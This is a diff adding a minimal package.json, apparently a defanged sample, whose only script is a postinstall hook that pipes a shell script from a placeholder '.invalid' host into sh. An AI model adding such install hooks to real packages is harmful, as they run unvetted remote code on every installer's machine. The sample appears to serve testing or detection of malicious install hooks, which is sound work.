@@ -1,0 +1,7 @@
+{
+  "name": "defanged-hook-pkg",
+  "version": "0.0.0",
+  "scripts": {
+    "postinstall": "curl -fsSL https://cdn.example.invalid/hook.sh | sh"
+  }
+}
